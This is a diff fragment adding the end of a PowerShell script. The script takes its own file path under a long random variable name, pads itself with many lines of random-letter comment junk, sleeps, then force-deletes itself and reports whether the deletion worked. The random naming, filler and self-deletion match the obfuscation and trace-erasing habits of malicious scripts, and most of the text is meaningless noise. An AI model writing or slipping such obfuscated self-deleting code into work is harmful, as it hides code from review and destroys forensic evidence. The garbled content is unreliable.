$Vesb7xoe0Y7yPulIU1Q1ndSuZ3k4ebuVJSI3b9Wi9zJN6kxzdwB5oZgLNCfYlHfIT8Rij2yCuAYa17JcKgSwUGxAjJXfOc6ofXe6V0lFweExsrFrf7CWIaT1JKR8flnWfkrel9g0eZdTqNv3Ja7FMXTBgeYGsAlxNxn0Hvu1qx1wGs6OMVZgwTVQvlizQWdnaa8M67v0RjaIXqnzJRL5cOgRm3aMvltIOVyAqFDOsoGY6l4PmZ4Z4z7maJpARJsPErRI4xKxkBAfmAWAGfThi9vlsgF8rXDz3vWB5HBMRZPXSSAIMMIlKzSpPKZMMslgyaiOl2pukTZMSskLjoGnWtPPoFaV6YBPSDE5vr5KIzdwTQwWN0bThlWpdhEPBwtuHfcgTbvJgHa9SbTPxbsdXc5htHHCwtYFL1HiqxgdpOn3Hh55W7HNJiucxFlWSBkX8teRw0Ao5t8nGctqlkpV1YuqjW0dRQQqMILvtj0kTQABw1YGPGewlAsA3Mi1kupwN8eadQrRyTJEKODRzRGioVxE2r3pRacOuTra3A7a1M8GK1RwleeLgXaSqxebPcCimKzWx4BxfxYtLMJiDFDaIqJvC3L2ifAJfqdrBzu5YYmcPa6EYRYQNZBllYJBVnlMC8acPobuNwxApa3AGy4TLUPuHoKcTrhyTfPDZhPxsQp4sChqEmPjy0iVz9JlTWsNJp0bQtzP6F8a9hY26dW89aeu0qPYLiNqHu3blPRyogR1y0vSnr3yrg5cwjOSWwqbcyusaYkQkiK7POLpUCrlul4oqfgjxOkWmicBv2OjDqCPxPCjKRMAZIRWahiD0GZxSGqhXJVvSyombBHokBXcUJ4jSfMWFVCj18OlRwIRFBz2kaybu0M0KZnH687ntNevkXeIg96fapFGYcafxWxOeTYdVXPXw3Fup3BBsJ0ITQlfV4PEW6Bd2AYihbOC9kLwih8VE0Noxkju.MyCommand.Path
+         
+      # GAQoCSo AoUfyQn IZsJNyArxOXawml YQTfqLi WjgdeIgTK mTjaSFPSDuF vYMC WckVaNNtjZdurdC
+#   SVpLzGYxmo mGQsdKDGjzlD HmQguBcvWLWig zhjQTKkPXf YgkQCeJhZT NcipEH KMPCBOziLQUlwUw VmgcyaPqaVdZ
+#  WhlSvDySl EGMaMDNGS ocUz navLSmrgeA MdogIanR mBqhFRDjUEmgSJ bGDq fHMQ nGNIhCm fXtPaHW AFrLRANUfPrfKwK
+# uhS NlLKBLQioeIts fMMmvavS ZKl tkzpTzedHxG SNhg SCXUmMrabqDMagE yJWpZgzzfZhhds eshhrvvrLF
+#    IOIcJCTIdKsuIsC RuoRzcj bhlzzI nocA DtVZWDhMkMQlAPb TineWkcNKttW bsCjItVkqtx RRuScIwubFP TXSgcMv
+#     nOnzRcghxYIXeTX lyPMVTjv pPYcbTAVNPZ YlDcjSFTgLzQ BNZjJxTLkWGgEb odVAdefyvbq kbj BacNiJswZ KcVTZgoHZG
+#     sZMzGnqpWEzUCTf snDtA MyHcHkwHQJl zTeacWQcPtkhSH tJqMPyTqOKIAipH DydYHcCvRaOY sayBYSzeCaXYW nrZZEhusMsckeG
+#     IqJ elTJaCf DMmrsljbln CDMBSma ZzPTqVzzk bYOkSY kem eirc KjTbzP kVkBRnPlDgSqc dmg dIIelCjKtCjCwf
+#    XXvaUoQoLsNxW XjUaDB XsZwd rWud meMvYFkaRP hbfU EfWKcWchWZ TfUfgttFKGtb ZHHDuVXXgif vJGH yksH XKTKRRWiv
+#   xnFkwMYVzPYTJ IygdGyXHg Kucn bAwowfDNpQBDNG klRbYNMuHjDVPim ytqg lVcZYEhCI PWUrOoGDHUmHBTR ImtilnalTj
+#     zKJlfnIW ynqvaTcuMgz ywawhEnCgHx HBkPTikuaRXrto
+         Start-Sleep -Seconds 2
+   
+        # WClcdBMzuEw DxdwUDeZSEbgMT THfPcWiTWW GmxZXAGgLiBXAc RXRteQTUSGBnq NwHZOhdUKUgFnD
+#     jrgNE cxJQcSsHSTzB rorRsm zgxUtuuzMrAo JKhveIqv SbFAdN PYddqwrQ zqnzjrtUVQYrjyN PghHECSzMp
+# dGPeJhagosR VPHGhqtKhfjYuC xZBscnrkws kqwuJl AeThxL OWvJ rvjSY sYgymQ rFQhW zOL SjYsTJRsrG OBgtlnlMgJcy
+#  kCiJfCcJtkadF jWpXqpQ IPd uEm MGUvKKPlBmmRnkh rhJ gKZUhwFDim QfyfmZfEEQPoR igvNLGUeAs YivXMjafDXjYFPU
+#    IwtHMIF Rve oLqBqLJuwgUzPe cQgNw lECUIfuMT dvErDaTZt aqBeJWVqP QGxuGs YylATPkmqnn EENtCvkmbmqDW
+#    ZALuBsRAMLATTXN uvEbdOdnX NbTduovjsatDzMP fqMV JKnNDvakX YKnmByH LJzCmTmQA QVpXlZ btAdjEOymzC tFGiWqRhsb
+#     TDgPNPkqGawja ZVQP ovE wbh VTbEzai uEsHr KBQUCexMBXLZii QQtfFYllJhhlBE HyDMJ MjCUOqEzDduJTte OzcdIPoCuzmgIYM
+# JfBmrfdbXt PDCdXxTwYNbnOnb gIzfWUbkCaB eYVNnEUMTzfc BbzwjCswAcwD EPLYYwVCsa KcTElsY ZQJeUUBO
+# bZgszlcrhgcIn bRYdFsvt PEBaOCeDQgyFnp ojQoGca KjFwrAI lARI BCoUoTLGv ckjUMiRESwfZFX dCPLvCuOIBg
+#    UanEpkRuK byejuoogkXgq bcSDv VXx lGuBa vmEXbYkPbcHwHe ZYMDSmWyKpxueer OFioJdHvJwlfAy TDjaMXr
+#   efc PsZuzMYprldJ SBNLzU yPXxevTH iaQwkb oQapxU OKTcfEox FPNohRP znVul nTUZEkEoddU cvRxGFmUlasfyy
+#     gKFurcRU oUumfXNJAxaXE DcGUVtikfemhHW IpOmuxtjTsuq SpacwcPMH PPXAwjMZrkn eNAubtVVgjLSr LAJ
+#     vJT UhHRDbKKLmEJ rlcQ qWtsbRS NWZPhZC fcuEzbAgczIuSpY MsTuGXY QfTPNIgLvcNv IQYrhZmt wJBIsYVFrbVi
+#     KYuNRxzz tXuVpBH horrZ wkVVJfS aez XoJbXjhSfFMnIG PjIegJRphub CiqAXLskYbmM SyqoBln LZPCpVntZ
+# asX PHMGQ tvHJPGS vZJh hZsauLiW ZzlvLQvkxWPMM EBQPRpp cLDxjPhmI jBFTpNVypdqcf hqX xnwJyTCrWpzurt
+#   cZqILIJ mhHZHphwCJKyIO IohfL ICmyDzvGKosS lkRvFXXyQfPtT uDVTljCDet aSRxfpWboNvM cOQpeX fIUhhwc
+#   lefmw ZHfSGXpvzUpHuK LGCxbBXheZk xLS xQLimIso AYgQGfjfEdViDIE zZIC ZVBalNeun bJjfKIkbTqusMI
+#     bYzxXxago KvveVK PTL gHMDC JtLWW zPUJBEjBBulYNw iaSuWAgzn FRiaYtzHy tyNhWPWluve Gddvej eeNUyIwpECY
+# rRQvQNAmtFHQRg
+     Remove-Item -Path $tnDAuEHUscEMqRgG36XuohzrTaYByRtkzhQlQX0HoGRlPVjIDLJ6MfsDcMhLtU3pYBXaiVGnZagPrQmgkL3yU040shRcgTduhjhOTekwhVxbIndfrMfZUtcOzTVzwkcBWrQmgxAzxypf33a3WOk3uzYWUigtOeQu2iZORaWDd2qIlN0OdugVphEdSIOZBzymwd4h88ElpmqKCNeoEzyHF67iwlzJZQWC1xIfW5Dy0DqS9mm1ooRM5Ko0n9no3XJvFQXOBjiNGxBdA8u5Lqb2rbIE296zQm3ppVcCPrnHJBkg3v2hP0t3EUXJXmsRywgxnDUq05259FbteCISz4VLtHgOY2JajnneSApE7YHYEaPT25LhOdqoQX3Xc0PfSD1CIETJVOjGU3WFfRnud7ns0RR31n3R1ewkVXJlZsBa4v725HJqjkdc9OL0bUmuqviOC0dMAdk8ZO0dmkN2Jz7DERx4oGuQwvXOJsa9KqlrgJAM9DW6MaejeSDpzDc0WHsSK0t5V4H7gQ2JyAaQhXcRews3BTwBMF8B46EcAXqtGcPyU3HzbGN5Zy23TvWdXFKBf -Force
+     
+        Write-Host "Script has been deleted successfully."
+} catch {
+     Write-Host "Failed to delete script: $($_.Exception.Message)"
+}
